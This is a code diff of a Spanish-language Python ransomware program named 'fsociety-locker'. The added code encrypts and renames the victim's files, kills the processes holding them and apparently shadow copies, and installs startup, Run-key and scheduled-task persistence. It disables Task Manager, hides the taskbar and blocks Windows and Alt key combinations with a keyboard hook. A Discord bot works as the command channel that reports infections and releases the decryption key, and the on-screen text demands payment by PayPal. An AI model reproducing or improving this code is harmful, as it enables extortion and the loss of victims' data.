                 yield p
 
 
-def _locked_name(p, taken):
-    base = p.stem if (NAME_STYLE == "stem" and p.suffix) else p.name
+def _locked_name(p: Path, taken: set) -> str:
+    base = p.name
+    if len(base) + len(LOCK_EXT) > 200:
+        base = base[:200 - len(LOCK_EXT)]
     cand = base + LOCK_EXT
-    i = 2
-    while cand.lower() in taken:
-        cand = f"{base} ({i}){LOCK_EXT}"
-        i += 1
+    if cand.lower() in taken:
+        return _free(base, LOCK_EXT, taken)
     return cand
 
 
 def _load_manifest():
     try:
-        data = json.loads(MANIFEST.read_text(encoding="utf-8"))
+        d = json.loads(MANIFEST.read_text(encoding="utf-8"))
     except Exception:
         return [], None
-    if not isinstance(data, dict):
+    if not isinstance(d, dict):
         return [], None
-    return (data.get("files") or []), data
+    out = []
+    for e in (d.get("files") or []):
+        if isinstance(e, list) and len(e) >= 3:
+            out.append([e[0], e[1], e[2], e[3] if len(e) > 3 else -1,
+                        e[4] if len(e) > 4 else "r"])
+    return out, d
+
+
+def flush_manifest():
+    if not LOCKED:
+        return
+    _atomic(MANIFEST, json.dumps({"t": time.time(), "n": len(LOCKED),
+                                  "files": LOCKED}, ensure_ascii=False))
 
 
 def _scan_locked(targets):
-    """Reconstruye entradas [dir, locked, original, size] de .fsoc huerfanos."""
     out = []
     for t in targets:
         t = Path(t)
         if not t.exists():
             continue
-        for root, _dirs, fs in os.walk(t):
+        for root, dirs, fs in os.walk(t):
             rp = Path(root)
             if rp == BASE or BASE in rp.parents:
                 continue
+            dirs[:] = [x for x in dirs if x not in SKIPDIR]
             for f in fs:
-                if not f.endswith(LOCK_EXT):
-                    continue
-                lp = rp / f
-                base = f[:-len(LOCK_EXT)]
-                on = base if NAME_STYLE == "name" else base + guess_ext(lp)
-                out.append([str(rp), f, on, _size(lp)])
+                if f.endswith(LOCK_EXT):
+                    lp = rp / f
+                    out.append([str(rp), f, f[:-len(LOCK_EXT)], _size(lp), "r"])
+    return out
+
+
+def usb_targets():
+    out = []
+    if os.name != "nt":
+        return out
+    try:
+        k32 = ctypes.windll.kernel32
+        buf = ctypes.create_unicode_buffer(512)
+        n = k32.GetLogicalDriveStringsW(512, buf)
+        for d in buf[:n].split("\x00"):
+            if d and k32.GetDriveTypeW(d) == 2:
+                out.append(Path(d))
+    except Exception:
+        pass
     return out
 
 
@@ -1015,66 +1310,136 @@ def lock(targets, progress=None):
     register_icon()
     if AUTOSTART_ON_BOOT:
         install_startup()
+        install_run()
+        if is_admin():
+            install_task()
+
+    if not STATE.get("wall"):
+        STATE["wall"] = get_wall()
+        save_config()
+
+    kill_holders()
+    kill_shadows()
+
+    mk = None
+    meta = _load_meta()
+    if meta and meta.get("wmk"):
+        try:
+            mk = _open(_kdf(cur_code(), bytes.fromhex(meta["salt"])),
+                       bytes.fromhex(meta["wn"]), bytes.fromhex(meta["wmk"]), MAGIC)
+        except Exception:
+            mk = None
+    if mk is None:
+        meta = new_meta(cur_code())
+        _save_meta(meta)
+        mk = _open(_kdf(cur_code(), bytes.fromhex(meta["salt"])),
+                   bytes.fromhex(meta["wn"]), bytes.fromhex(meta["wmk"]), MAGIC)
+    STATE["mk"] = mk
+
+    if SET_WALLPAPER and build_wall():
+        set_wall(WALL)
+    if DISABLE_TASKMGR:
+        disable_taskmgr()
+    if HIDE_EXT:
+        hide_ext()
+    kill_explorer()
+
+    prev, _ = _load_manifest()
+    seen = {(e[0].lower(), e[1].lower()) for e in prev}
+    LOCKED.clear()
+    LOCKED.extend([e for e in prev if (Path(e[0]) / e[1]).exists()])
 
     by_dir = {}
     for p in iter_files(targets):
         by_dir.setdefault(str(p.parent), []).append(p)
 
-    files = []
     for d, paths in by_dir.items():
         taken = {x.lower() for x in _listdir(d)}
         for p in sorted(paths, key=lambda x: x.name.lower()):
             new = _locked_name(p, taken)
-            final = _move(p, p.with_name(new), taken)
+            staging = p.with_name(p.name + ".enc")
+            if _encrypt(p, staging, mk):
+                final = _move(staging, p.with_name(new), taken)
+                mode = "c"
+                if final is not None:
+                    try:
+                        p.unlink()
+                    except Exception:
+                        pass
+            else:
+                final = _move(p, p.with_name(new), taken)
+                mode = "r"
             if final is None:
-                continue                     # en uso irremediable -> se deja igual
-            files.append([d, final.name, p.name, _size(final)])
-            if progress and len(files) % 25 == 0:
-                progress(len(files))
+                continue
+            if (d.lower(), final.name.lower()) in seen:
+                continue
+            LOCKED.append([d, final.name, p.name, _size(final), mode])
+            if progress and len(LOCKED) % 20 == 0:
+                progress(len(LOCKED))
+                if len(LOCKED) % 200 == 0:
+                    flush_manifest()
 
-    MANIFEST.write_text(json.dumps({"t": time.time(), "n": len(files), "files": files},
-                                   ensure_ascii=False), encoding="utf-8")
+    flush_manifest()
     hide(BASE)
     _refresh_shell()
 
-    # ATAQUE NUEVO -> la clave arranca OCULTA hasta que el atacante haga !code
     STATE["key_shown"] = ""
     save_config()
     if progress:
-        progress(len(files))
-    return len(files)
+        progress(len(LOCKED))
+    return len(LOCKED)
 
 
-def unlock(targets=None, progress=None):
+def unlock(mk, targets=None, progress=None):
     targets = targets or TARGETS
-    items, _data = _load_manifest()
+    items, _d = _load_manifest()
     if not items:
-        items = _scan_locked(targets)        # manifiesto perdido -> rescatar huerfanos
+        items = _scan_locked(targets)
     if not items:
         return 0, 0
 
     total = len(items)
     done, fallos = 0, []
+    cache = {}
     for i, item in enumerate(items):
-        d, ln, on = item[0], item[1], item[2]
+        d, ln, on, _sz, mode = item[:5]
         lp = Path(d) / ln
         if not lp.exists():
             continue
         if str(lp).lower() == str(Path(d) / on).lower():
             continue
-        taken = {x.lower() for x in _listdir(d)}
-        final = _move(lp, Path(d) / on, taken)   # si ya existe -> 'nombre (2).ext'
-        if final is None:
-            fallos.append([d, ln, on, _size(lp)])
+        taken = cache.get(d)
+        if taken is None:
+            taken = cache[d] = {x.lower() for x in _listdir(d)}
+        if mode == "c":
+            if mk is None:
+                fallos.append(item)
+            else:
+                tmp = lp.with_name(lp.name + ".dec")
+                ok = _decrypt(lp, tmp, mk) and _move(tmp, Path(d) / on, taken) is not None
+                if ok:
+                    done += 1
+                    try:
+                        lp.unlink()
+                    except Exception:
+                        pass
+                else:
+                    fallos.append(item)
+                    try:
+                        tmp.unlink()
+                    except Exception:
+                        pass
         else:
-            done += 1
-        if progress and (i % 25 == 0 or i == total - 1):
+            if _move(lp, Path(d) / on, taken) is None:
+                fallos.append(item)
+            else:
+                done += 1
+        if progress and (i % 20 == 0 or i == total - 1):
             progress(i + 1, total)
 
     if fallos:
-        MANIFEST.write_text(json.dumps({"t": time.time(), "n": len(fallos),
-                                        "files": fallos}, ensure_ascii=False),
-                            encoding="utf-8")
+        _atomic(MANIFEST, json.dumps({"t": time.time(), "n": len(fallos),
+                                      "files": fallos}, ensure_ascii=False))
     else:
         try:
             MANIFEST.unlink()
@@ -1085,7 +1450,7 @@ def unlock(targets=None, progress=None):
     return done, len(fallos)
 
 
-def rescue_scan(targets):
+def rescue_names(targets):
     items = _scan_locked(targets)
     n = 0
     for item in items:
@@ -1096,18 +1461,11 @@ def rescue_scan(targets):
         taken = {x.lower() for x in _listdir(d)}
         if _move(lp, Path(d) / on, taken) is not None:
             n += 1
-    if MANIFEST.exists():
-        try:
-            MANIFEST.unlink()
-        except Exception:
-            pass
-    unregister_icon()
-    _refresh_shell()
     return n
 
 
 # ===========================================================
-# 7) FOCO + BLOQUEO DE TECLAS
+# 8) FOCO + TECLADO
 # ===========================================================
 def _hwnd(root):
     try:
@@ -1145,64 +1503,70 @@ def start_key_blocker():
         return
 
     def worker():
+        import ctypes.wintypes as wt
+        u32 = ctypes.WinDLL("user32", use_last_error=True)
+        k32 = ctypes.WinDLL("kernel32", use_last_error=True)
+        LRESULT = ctypes.c_ssize_t
+        HOOKPROC = ctypes.WINFUNCTYPE(LRESULT, ctypes.c_int, wt.WPARAM, wt.LPARAM)
+
+        class KBD(ctypes.Structure):
+            _fields_ = [("vkCode", wt.DWORD), ("scanCode", wt.DWORD),
+                        ("flags", wt.DWORD), ("time", wt.DWORD),
+                        ("dwExtraInfo", ctypes.POINTER(ctypes.c_ulong))]
+
+        u32.CallNextHookEx.restype = LRESULT
+        u32.CallNextHookEx.argtypes = [ctypes.c_void_p, ctypes.c_int,
+                                       wt.WPARAM, wt.LPARAM]
+        u32.GetAsyncKeyState.restype = ctypes.c_short
+        u32.SetWindowsHookExW.restype = ctypes.c_void_p
+        u32.SetWindowsHookExW.argtypes = [ctypes.c_int, HOOKPROC,
+                                          ctypes.c_void_p, wt.DWORD]
+        u32.UnhookWindowsHookEx.argtypes = [ctypes.c_void_p]
+
+        def proc(nCode, wParam, lParam):
+            try:
+                if nCode == 0:
+                    kb = ctypes.cast(lParam, ctypes.POINTER(KBD)).contents
+                    vk = kb.vkCode
+                    if vk in (0x5B, 0x5C):
+                        return 1
+                    if vk == 0x1B and (u32.GetAsyncKeyState(0x11) & 0x8000):
+                        return 1
+                    if HARD_MODE and (u32.GetAsyncKeyState(0x12) & 0x8000):
+                        if vk in (0x09, 0x1B, 0x73):
+                            return 1
+            except Exception:
+                pass
+            return u32.CallNextHookEx(None, nCode, wParam, lParam)
+
+        fn = HOOKPROC(proc)
+
         while True:
             try:
-                import ctypes.wintypes as wt
-                u32 = ctypes.WinDLL("user32", use_last_error=True)
-                k32 = ctypes.WinDLL("kernel32", use_last_error=True)
-                LRESULT = ctypes.c_ssize_t
-                HOOKPROC = ctypes.WINFUNCTYPE(LRESULT, ctypes.c_int, wt.WPARAM, wt.LPARAM)
-
-                class KBD(ctypes.Structure):
-                    _fields_ = [("vkCode", wt.DWORD), ("scanCode", wt.DWORD),
-                                ("flags", wt.DWORD), ("time", wt.DWORD),
-                                ("dwExtraInfo", ctypes.POINTER(ctypes.c_ulong))]
-
-                u32.CallNextHookEx.restype = LRESULT
-                u32.CallNextHookEx.argtypes = [ctypes.c_void_p, ctypes.c_int,
-                                               wt.WPARAM, wt.LPARAM]
-                u32.GetAsyncKeyState.restype = ctypes.c_short
-                u32.SetWindowsHookExW.restype = ctypes.c_void_p
-                u32.SetWindowsHookExW.argtypes = [ctypes.c_int, HOOKPROC,
-                                                  ctypes.c_void_p, wt.DWORD]
-                u32.GetMessageW.argtypes = [ctypes.POINTER(wt.MSG), ctypes.c_void_p,
-                                            wt.UINT, wt.UINT]
-
-                def proc(nCode, wParam, lParam):
-                    try:
-                        if nCode == 0:
-                            kb = ctypes.cast(lParam, ctypes.POINTER(KBD)).contents
-                            vk = kb.vkCode
-                            if vk in (0x5B, 0x5C):
-                                return 1
-                            alt = u32.GetAsyncKeyState(0x12) & 0x8000
-                            ctrl = u32.GetAsyncKeyState(0x11) & 0x8000
-                            if vk == 0x1B and ctrl:
-                                return 1
-                            if HARD_MODE and alt:
-                                if vk in (0x09, 0x1B, 0x73):
-                                    return 1
-                    except Exception:
-                        pass
-                    return u32.CallNextHookEx(None, nCode, wParam, lParam)
-
-                keep = HOOKPROC(proc)
-                if not u32.SetWindowsHookExW(13, keep, k32.GetModuleHandleW(None), 0):
+                h = u32.SetWindowsHookExW(13, fn, k32.GetModuleHandleW(None), 0)
+                if not h:
                     time.sleep(0.5)
                     continue
                 msg = wt.MSG()
-                while u32.GetMessageW(ctypes.byref(msg), None, 0, 0) > 0:
-                    u32.TranslateMessage(ctypes.byref(msg))
-                    u32.DispatchMessageW(ctypes.byref(msg))
+                deadline = time.time() + 25
+                while time.time() < deadline:
+                    if u32.PeekMessageW(ctypes.byref(msg), None, 0, 0, 1):
+                        if msg.message == 0x12:
+                            continue
+                        u32.TranslateMessage(ctypes.byref(msg))
+                        u32.DispatchMessageW(ctypes.byref(msg))
+                    else:
+                        time.sleep(0.01)
+                u32.UnhookWindowsHookEx(h)
             except Exception:
                 pass
-            time.sleep(0.5)
+            time.sleep(0.3)
 
     threading.Thread(target=worker, daemon=True).start()
 
 
 # ===========================================================
-# 8) BOT DISCORD
+# 9) BOT
 # ===========================================================
 class DiscordBot:
     API = "https://discord.com/api/v10"
@@ -1216,9 +1580,23 @@ class DiscordBot:
         self.ultimo = {}
         self.refrescar_en = 0
         self.vivo = True
-        self._vig_init = False
-        self._vig_ex = False
-        self._vig_sig = None
+        self._vig = None
+        self._load_cursor()
+
+    def _load_cursor(self):
+        try:
+            d = json.loads(BOTCUR.read_text(encoding="utf-8"))
+            if isinstance(d, dict):
+                self.ultimo = {str(k): str(v) for k, v in (d.get("cur") or {}).items()}
+                self._vig = d.get("vig")
+        except Exception:
+            pass
+
+    def _save_cursor(self):
+        try:
+            _atomic(BOTCUR, json.dumps({"cur": self.ultimo, "vig": self._vig}))
+        except Exception:
+            pass
 
     def _req(self, metodo, ruta, cuerpo=None):
         import urllib.request
@@ -1226,7 +1604,7 @@ class DiscordBot:
         data = json.dumps(cuerpo).encode() if cuerpo is not None else None
         req = urllib.request.Request(self.API + ruta, data=data, method=metodo)
         req.add_header("Authorization", f"Bot {self.token}")
-        req.add_header("User-Agent", "fsociety-locker/9 (python)")
+        req.add_header("User-Agent", "fsociety-locker/10 (python)")
         if data:
             req.add_header("Content-Type", "application/json")
         try:
@@ -1266,7 +1644,7 @@ class DiscordBot:
 
     def revisar(self, cid, yo):
         after = self.ultimo.get(cid)
-        q = "?limit=1" if after is None else f"?limit=5&after={after}"
+        q = "?limit=1" if after is None else f"?limit=25&after={after}"
         st, msgs = self._req("GET", f"/channels/{cid}/messages{q}")
         if st == 429 and isinstance(msgs, dict):
             time.sleep(float(msgs.get("retry_after", 1.0)))
@@ -1275,16 +1653,15 @@ class DiscordBot:
             return
         msgs.sort(key=lambda m: int(m["id"]))
         self.ultimo[cid] = msgs[-1]["id"]
+        self._save_cursor()
         if after is None:
             return
         for m in msgs:
             if (m.get("author") or {}).get("id") == yo:
                 continue
             txt = (m.get("content") or "").strip()
-            if txt:
+            if txt.startswith("!"):
                 self.responder(cid, txt, m)
-
-    # ---------- utilidades ----------
 
     def _di(self, cid, texto, ref=None):
         cuerpo = {"content": texto}
@@ -1300,7 +1677,6 @@ class DiscordBot:
                 pass
 
     def revelar(self):
-        """Marca la clave como ENTREGADA (aparece en pantalla) y la devuelve."""
         c = cur_code()
         STATE["key_shown"] = c
         save_config()
@@ -1328,69 +1704,93 @@ class DiscordBot:
         try:
             d = json.loads(MANIFEST.read_text(encoding="utf-8"))
             el = int(time.time() - d.get("t", time.time()))
-            return (f"🔒 secuestrado · {d.get('n', 0)} archivos · "
+            return (f"secuestrado · {d.get('n', 0)} archivos · "
                     f"{el // 3600:02d}:{(el % 3600) // 60:02d}:{el % 60:02d}")
         except Exception:
-            return "🔓 libre (sin manifest)"
+            return "libre (sin manifest)"
 
-    # ---------- comandos ----------
+    def _owner(self, autor):
+        return (not OWNER_ID) or autor == OWNER_ID
 
     def responder(self, cid, txt, msg):
-        low = txt.lower().strip()
         partes = txt.strip().split()
-        cmd = partes[0].lower() if partes else ""
+        cmd = partes[0].lower()
         autor = (msg.get("author") or {}).get("id") or ""
 
-        if cmd in ("!code", "!clave", "!key", "!codigo"):
+        if cmd in ("!code", "!clave", "!key"):
             c = self.revelar()
-            texto = f"🔑 clave entregada: `{c}`"
-            if low.endswith("dm") or " dm" in low:
+            texto = f"clave entregada: `{c}`"
+            if "dm" in [p.lower() for p in partes[1:]]:
                 st, dm = self._req("POST", "/users/@me/channels", {"recipient_id": autor})
                 if st in (200, 201) and isinstance(dm, dict):
                     self._req("POST", f"/channels/{dm['id']}/messages", {"content": texto})
                     return
             self._di(cid, texto, msg["id"])
 
-        elif cmd in ("!setcode", "!setclave", "!nuevacode"):
-            if OWNER_ID and autor != OWNER_ID:
-                self._di(cid, "⛔ solo el dueño puede cambiar la clave", msg["id"])
+        elif cmd == "!setcode":
+            if not self._owner(autor):
+                self._di(cid, "solo el dueño", msg["id"])
                 return
-            if len(partes) < 2:
-                self._di(cid, "uso: `!setcode NUEVACLAVE`", msg["id"])
+            if len(partes) < 3:
+                self._di(cid, "uso: `!setcode VIEJA NUEVA`", msg["id"])
                 return
-            nuevo = " ".join(partes[1:]).strip()
-            STATE["code"] = nuevo
-            STATE["key_shown"] = ""      # no se muestra hasta que uses !code
-            save_config()
-            self._avisar(f"clave cambiada a '{nuevo}'")
-            self._di(cid, f"✅ clave cambiada a `{nuevo}` (usa `!code` para entregarla)",
-                     msg["id"])
+            if set_code(partes[1], partes[2]):
+                STATE["code"] = partes[2]
+                STATE["key_shown"] = ""
+                save_config()
+                self._di(cid, f"clave cambiada a `{partes[2]}` (usa `!code`)", msg["id"])
+            else:
+                self._di(cid, "clave actual incorrecta", msg["id"])
 
-        elif cmd in ("!reset", "!rotar"):
-            STATE["key_shown"] = ""
-            STATE["code"] = new_code()
-            save_config()
-            self._avisar(f"clave rotada a '{cur_code()}'")
-            self._di(cid, f"♻️ clave nueva: `{cur_code()}` (usa `!code` para entregarla)",
-                     msg["id"])
+        elif cmd == "!reset":
+            if not self._owner(autor):
+                self._di(cid, "solo el dueño", msg["id"])
+                return
+            vieja = partes[1] if len(partes) > 1 else cur_code()
+            nueva = new_code()
+            if set_code(vieja, nueva):
+                STATE["code"] = nueva
+                STATE["key_shown"] = ""
+                save_config()
+                self._di(cid, f"clave rotada a `{nueva}` (usa `!code`)", msg["id"])
+            else:
+                self._di(cid, "clave actual incorrecta", msg["id"])
+
+        elif cmd == "!restore":
+            if not self._owner(autor):
+                self._di(cid, "solo el dueño", msg["id"])
+                return
+            mk = try_code(cur_code())
+            if mk is None:
+                self._di(cid, "sin clave utilizable (vencida o borrada)", msg["id"])
+                return
+            BOT_Q.put(("restore", mk))
+            self._di(cid, "restaurando...", msg["id"])
+
+        elif cmd in ("!names", "!nombres"):
+            if not self._owner(autor):
+                self._di(cid, "solo el dueño", msg["id"])
+                return
+
+            def _n():
+                c = rescue_names(TARGETS)
+                self._di(cid, f"nombres recuperados: {c}", msg["id"])
+            threading.Thread(target=_n, daemon=True).start()
 
         elif cmd == "!id":
             self._di(cid, f"id de este canal: `{cid}`", msg["id"])
 
-        elif cmd in ("!status", "!info", "!ataque"):
-            self._di(cid, f"{self.estado()}\nclave activa: `{cur_code()}`", msg["id"])
+        elif cmd in ("!status", "!info"):
+            self._di(cid, f"{self.estado()}\nclave: `{cur_code()}`\n"
+                          f"dueño: {'si' if OWNER_ID else 'cualquiera'}", msg["id"])
 
         elif cmd == "!ping":
-            self._di(cid, "pong 🏓", msg["id"])
+            self._di(cid, "pong", msg["id"])
 
-        elif cmd in ("!help", "!ayuda"):
-            self._di(cid,
-                     "`!code` entrega la clave (aparece en pantalla)\n"
-                     "`!setcode NUEVA` cambia la clave · `!reset` rota clave\n"
-                     "`!status` estado · `!id` id del canal · `!ping`",
-                     msg["id"])
-
-    # ---------- vigia de ataque ----------
+        elif cmd == "!help":
+            self._di(cid, "`!code` entrega la clave · `!setcode VIEJA NUEVA`\n"
+                          "`!reset [VIEJA]` rota · `!restore` restaura ya\n"
+                          "`!names` solo devuelve nombres · `!status` · `!id`", msg["id"])
 
     def _vigilar(self):
         if not NOTIFY_ON_ATTACK:
@@ -1400,38 +1800,36 @@ class DiscordBot:
         if ex:
             try:
                 d = json.loads(MANIFEST.read_text(encoding="utf-8"))
-                sig = (int(d.get("n", 0)), int(d.get("t", 0)))
+                sig = [int(d.get("n", 0)), int(d.get("t", 0))]
             except Exception:
                 sig = None
-        if not self._vig_init:
-            self._vig_init = True
-            self._vig_ex, self._vig_sig = ex, sig
+        if self._vig is None:
+            self._vig = {"ex": ex, "sig": sig}
+            self._save_cursor()
             if ex and sig:
-                self.notify(f"🔴 ATAQUE EN CURSO\narchivos: `{sig[0]}`\n"
+                self.notify(f"ATAQUE EN CURSO\narchivos: `{sig[0]}`\n"
                             f"clave: `{cur_code()}`\nentrega: `!code`")
             return
-        if ex != self._vig_ex or (ex and sig != self._vig_sig):
-            self._vig_ex, self._vig_sig = ex, sig
+        if ex != self._vig["ex"] or (ex and sig != self._vig["sig"]):
+            self._vig = {"ex": ex, "sig": sig}
+            self._save_cursor()
             if ex and sig:
-                self.notify(f"🔴 NUEVO ATAQUE\narchivos: `{sig[0]}`\n"
+                self.notify(f"NUEVO ATAQUE\narchivos: `{sig[0]}`\n"
                             f"clave: `{cur_code()}`\nentrega: `!code`")
             elif not ex:
-                self.notify("✅ archivos restaurados · clave consumida")
+                self.notify("archivos restaurados")
 
     def correr(self):
         if not self.token:
-            self.log("[bot] sin token.")
             return
         yo = self.quien_soy()
         if not yo:
-            self.log("[bot] token invalido o sin internet.")
+            self.log("[bot] token invalido")
             return
-        self.log(f"[bot] conectado como {yo.get('username')}")
         self.canales = self.buscar_canales()
-        self.log(f"[bot] vigilando {len(self.canales)} canales. escribe !code")
         while self.vivo:
             try:
-                load_config()                      # <- clave fresca de otros procesos
+                load_config()
                 if time.time() > self.refrescar_en:
                     self.refrescar_en = time.time() + 300
                     if not self.canales:
@@ -1450,38 +1848,49 @@ class DiscordBot:
 _BOT = None
 
 
-def start_bot(token=None):
+def start_bot():
     global _BOT
-    if _BOT is not None:
+    if _BOT is not None or not DISCORD_TOKEN or not BOT_AUTOSTART:
         return
-    tok = token or DISCORD_TOKEN
-    if not tok:
-        return
-    _BOT = DiscordBot(tok,
+    _BOT = DiscordBot(DISCORD_TOKEN,
                       on_key=lambda c: BOT_Q.put(("key", c)),
                       on_info=lambda t: BOT_Q.put(("info", t)))
     threading.Thread(target=_BOT.correr, daemon=True).start()
 
 
-def bot_notify(texto):
-    if _BOT is not None:
-        threading.Thread(target=_BOT.notify, args=(texto,), daemon=True).start()
-
-
 # ===========================================================
-# 9) INTERFAZ
+# 10) INTERFAZ
 # ===========================================================
 def pick_family(root):
     try:
         import tkinter.font as tkfont
         fams = set(tkfont.families(root))
         for f in ("Consolas", "Cascadia Mono", "Lucida Console", "Courier New",
-                  "DejaVu Sans Mono", "Liberation Mono", "Menlo", "Monaco"):
+                  "DejaVu Sans Mono", "Liberation Mono"):
             if f in fams:
                 return f
     except Exception:
         pass
     return "TkFixedFont"
+
+
+def taskbar(show: bool):
+    if os.name != "nt":
+        return
+    try:
+        u32 = ctypes.windll.user32
+        u32.FindWindowW.restype = ctypes.c_void_p
+        u32.FindWindowW.argtypes = [ctypes.c_wchar_p, ctypes.c_wchar_p]
+        u32.ShowWindow.argtypes = [ctypes.c_void_p, ctypes.c_int]
+        for cls in ("Shell_TrayWnd", "Shell_SecondaryTrayWnd"):
+            h = u32.FindWindowW(cls, None)
+            if h:
+                u32.ShowWindow(h, 5 if show else 0)
+    except Exception:
+        pass
+
+
+atexit.register(lambda: taskbar(True))
 
 
 class GUI:
@@ -1498,8 +1907,9 @@ class GUI:
         self.unlocking = False
         self.pending = None
         self.pay_mode = False
+        self.wiped = False
         self.key_shown = STATE.get("key_shown") or None
-        if self.locking:                 # ATAQUE NUEVO: nada visible hasta !code
+        if self.locking:
             self.key_shown = None
         self.q = queue.Queue()
         self.fam = pick_family(root)
@@ -1525,8 +1935,6 @@ class GUI:
         if self.locking:
             threading.Thread(target=self._lock_worker, daemon=True).start()
 
-    # ---------------- layout ----------------
-
     def _build(self):
         tk = self.tk
         r = self.root
@@ -1542,11 +1950,9 @@ class GUI:
         outer = tk.Frame(edge, bg=BLACK)
         outer.pack(fill="both", expand=True, padx=2, pady=2)
 
-        # ---- pie (input) ----
         foot = tk.Frame(outer, bg="#0d0002", highlightbackground=RD_MID, highlightthickness=1)
         foot.pack(side="bottom", fill="x")
-        left_accent = tk.Frame(foot, bg=RD, width=4)
-        left_accent.pack(side="left", fill="y")
+        tk.Frame(foot, bg=RD, width=4).pack(side="left", fill="y")
         tk.Label(foot, text="  CLAVE", bg="#0d0002", fg=RD,
                  font=self.f_big).pack(side="left", padx=(18, 10), pady=13)
         self.entry = tk.Entry(foot, width=16, justify="center", font=self.f_ent,
@@ -1561,17 +1967,15 @@ class GUI:
         self.status = tk.Label(foot, text="", bg="#0d0002", fg=ACC, font=self.f_big)
         self.status.pack(side="right", padx=22)
 
-        # ---- barra superior ----
         top = tk.Frame(outer, bg=RD_DARK, height=26)
         top.pack(side="top", fill="x")
-        tk.Label(top, text="  ▚▞ FSOCIETY://LOCKER", bg=RD_DARK, fg=RD,
+        tk.Label(top, text="  FSOCIETY://LOCKER", bg=RD_DARK, fg=RD,
                  font=self.f_small).pack(side="left", pady=4)
         self.top_timer = tk.Label(top, text="", bg=RD_DARK, fg=ACC, font=self.f_small)
         self.top_timer.pack(side="right", padx=14)
         tk.Label(top, text="Ctrl+Shift+Q = salir   ", bg=RD_DARK, fg=RD_MID,
                  font=self.f_small).pack(side="right")
 
-        # ---- cuerpo ----
         body = tk.Frame(outer, bg=BLACK)
         body.pack(side="top", fill="both", expand=True, padx=30, pady=16)
 
@@ -1598,8 +2002,7 @@ class GUI:
         tk.Label(hr, text="5 / 9 / 2015", bg=BLACK, fg=ACC_DIM,
                  font=self.f_small).pack(anchor="w")
 
-        sep = tk.Frame(left, bg=RD_DARK, height=1)
-        sep.pack(fill="x", pady=(14, 12))
+        tk.Frame(left, bg=RD_DARK, height=1).pack(fill="x", pady=(14, 12))
 
         self.txt = tk.Text(left, bg=BLACK, fg=RD, font=self.f_mono, wrap="word",
                            relief="flat", borderwidth=0, highlightthickness=0,
@@ -1638,7 +2041,7 @@ class GUI:
         p = tk.Frame(parent, bg="#0a0002", highlightbackground=RD, highlightthickness=2)
         p.pack(side="right", fill="y", padx=(26, 0), ipadx=20, ipady=14)
 
-        tk.Label(p, text="▚ RESCATE ▞", bg="#0a0002", fg=RD,
+        tk.Label(p, text="RESCATE", bg="#0a0002", fg=RD,
                  font=(self.fam, 11 if self.compact else 14, "bold")).pack()
         tk.Label(p, text=f"{RANSOM_AMOUNT} {RANSOM_CURR}", bg="#0a0002", fg="#ffffff",
                  font=(self.fam, 17 if self.compact else 22, "bold")).pack(pady=(2, 10))
@@ -1655,11 +2058,11 @@ class GUI:
         tk.Label(p, text=PAYPAL_TEXT, bg="#0a0002", fg=RD,
                  font=self.f_small, wraplength=180).pack()
 
-        tk.Button(p, text="► PAGAR", command=self._pay, bg=RD_DARK, fg=RD,
+        tk.Button(p, text="PAGAR", command=self._pay, bg=RD_DARK, fg=RD,
                   activebackground=RD, activeforeground=BLACK, relief="flat",
                   font=self.f_big, highlightthickness=1,
                   highlightbackground=RD).pack(fill="x", pady=(12, 5))
-        tk.Button(p, text="✓ YA PAGUE", command=self._verify, bg="#0a0002", fg=RD_MID,
+        tk.Button(p, text="YA PAGUE", command=self._verify, bg="#0a0002", fg=RD_MID,
                   activebackground=RD, activeforeground=BLACK, relief="flat",
                   font=self.f_small, highlightthickness=1,
                   highlightbackground=RD_DIM).pack(fill="x")
@@ -1673,19 +2076,16 @@ class GUI:
 
         tk.Label(p, text="CLAVE ENTREGADA", bg="#0a0002", fg=RD_DIM,
                  font=self.f_small).pack()
-        self.key_lbl = tk.Label(p, text="· · ·", bg="#0a0002",
-                                fg=RD_DARK,
+        self.key_lbl = tk.Label(p, text=". . .", bg="#0a0002", fg=RD_DARK,
                                 font=(self.fam, 15 if self.compact else 18, "bold"),
                                 cursor="hand2")
         self.key_lbl.pack(pady=(4, 0))
         self.key_lbl.bind("<Button-1>", lambda e: self._use_key())
-        self.key_hint = tk.Label(p, text=("(escribe !code en discord)" if UI_VERBOSE else ""),
-                                 bg="#0a0002", fg=RD_DARK, font=self.f_small)
+        self.key_hint = tk.Label(p, text="", bg="#0a0002", fg=RD_DARK,
+                                 font=self.f_small)
         self.key_hint.pack(pady=(4, 0))
         if self.key_shown:
             self._render_key(self.key_shown)
-
-    # ---------------- texto ----------------
 
     def _append(self, text, tag="green"):
         self.txt.insert("end", text, tag)
@@ -1705,50 +2105,37 @@ class GUI:
 
     def _type(self, i):
         if UI_VERBOSE:
-            script = [
-                ("[ fsociety ] conexion establecida.", "dim"),
-                ("escaneando unidades...", "dim"),
-                ("", "green"),
-                ("hemos tomado tus archivos.", "white"),
-                ("tus archivos estan secuestrados.", "green"),
-                ("si reportas a la policia, borraremos tus archivos.", "dim"),
-                ("", "green"),
-                ("PARA RECUPERARLOS HAY QUE PAGAR.", "red"),
-                ("paga al PAYPAL y luego te enviaremos la clave.", "mid"),
-                ("la clave aparecera aqui o en el panel derecho.", "green"),
-            ]
+            script = [("[ fsociety ] conexion establecida.", "dim"),
+                      ("escaneando unidades...", "dim"), ("", "green"),
+                      ("hemos tomado tus archivos.", "white"),
+                      ("tus archivos estan cifrados.", "green"), ("", "green"),
+                      ("PARA RECUPERARLOS HAY QUE PAGAR.", "red"),
+                      ("paga al PAYPAL y recibiras la clave.", "mid")]
         else:
-            script = [
-                ("[ fsociety ] conexion establecida.", "dim"),
-                ("", "green"),
-                ("hemos tomado tus archivos.", "white"),
-                ("tus archivos estan secuestrados.", "green"),
-                ("", "green"),
-                ("PARA RECUPERARLOS HAY QUE PAGAR.", "red"),
-            ]
+            script = [("[ fsociety ] conexion establecida.", "dim"), ("", "green"),
+                      ("hemos tomado tus archivos.", "white"),
+                      ("tus archivos estan cifrados.", "green"), ("", "green"),
+                      ("PARA RECUPERARLOS HAY QUE PAGAR.", "red")]
         if i >= len(script):
             return
         text, tag = script[i]
         self._reveal(text + "\n", tag, 0, lambda: self._type(i + 1))
 
-    # ---------------- clave ----------------
-
     def _render_key(self, c):
         try:
             self.key_lbl.config(text=c, fg=RD)
-            self.key_hint.config(text="(clic para rellenar)" if UI_VERBOSE else "")
+            self.key_hint.config(text="(clic para rellenar)")
         except Exception:
             pass
 
     def _clear_key(self):
         try:
-            self.key_lbl.config(text="· · ·", fg=RD_DARK)
-            self.key_hint.config(text="(escribe !code en discord)" if UI_VERBOSE else "")
+            self.key_lbl.config(text=". . .", fg=RD_DARK)
+            self.key_hint.config(text="")
         except Exception:
             pass
 
